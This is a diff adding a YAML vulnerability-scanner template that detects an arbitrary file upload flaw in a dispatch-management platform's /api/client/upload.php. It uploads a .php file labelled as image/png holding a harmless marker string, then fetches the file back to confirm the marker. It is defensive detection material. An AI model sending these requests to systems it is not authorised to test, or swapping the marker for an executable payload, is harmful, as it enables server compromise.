@@ -1,0 +1,85 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1241
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /api/client/upload.php
+    Headers: 'Content-Type: multipart/form-data; boundary=----WebKitFormBoundarySwvD8hSn3Z0sHfMu'
+    PostData: |-
+      ------WebKitFormBoundarySwvD8hSn3Z0sHfMu
+      Content-Disposition: form-data; name="ulfile";filename="$fn.php"
+      Content-Type: image/png
+
+      TSSECHOPROBE7361
+      ------WebKitFormBoundarySwvD8hSn3Z0sHfMu--
+    AdditionalParams: $fn=tss{{randAlpha:6}}
+    Remark: 第1步：上传随机名探测文件（内容为无害标记串，非 webshell）
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /$up
+    Headers: ""
+    PostData: ""
+    AdditionalParams: |-
+      $p=regexExtract(GetRespBody(0), [\w/.-]*$fn\.[a-z0-9]{2,4})
+      $up=trimLeft($p, /)
+    Remark: 第2步：从上传响应中提取文件路径并回读，验证标记串
+    ExecuteCondition: isNotEmpty($up)
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: TSSECHOPROBE7361
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 指挥调度平台client_upload存在任意文件上传漏洞
+    Description: |-
+      指挥调度管理平台是一个专业针对通信行业的管理平台。该产品旨在提供高效的指挥调度喝管理解决方案，以帮助通信运营商或相关机构实现更好的运营效率和服务质量。该平台提供强大的指挥调度功能，可以实时监控和管理通信网络设备、维护人员和工作任务等。用户可以通过该平台发送指令、调度人员、分配任务。指挥调度平台client_upload存在任意文件上传漏洞，攻击者可通过该漏洞获取服务器权限。
+      两步回读验证：第 1 步上传随机文件名的无害标记文件（内容 TSSECHOPROBE7361，非 webshell）；第 2 步从上传响应中提取文件路径（提取不到则终止，不发送回读请求），回读验证标记串。
+      服务端重命名上传文件、响应不包含文件路径或禁止脚本扩展解析时漏报。上传内容为无害探测标记，非 webshell。
+      扫描时发送上述探测请求，当响应中出现所述特征时即判定存在该漏洞；未出现则视为不存在或已修复。
+    Solution: 对上传文件做扩展名与内容白名单校验；存储目录与执行权限隔离；升级官方修复版本。
+    AffectedProducts: web.body="app/structure/departments.php"
+  en:
+    Name: clientupload Arbitrary File Upload (Fetch-back Verify)
+    Description: |-
+      Two-step fetch-back: step 1 uploads a harmless marker file with a random name (content TSSECHOPROBE7361, no webshell); step 2 extracts the upload path from the response (stops early when absent) and reads it back to confirm the marker.
+      Misses when the server renames uploads, the response omits the path, or script extensions are blocked. The upload content is a harmless probe marker, not a webshell.
+    Solution: Whitelist-validate uploaded file extensions and content; isolate storage from execution; upgrade to the official fixed version.
+    AffectedProducts: clientupload
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
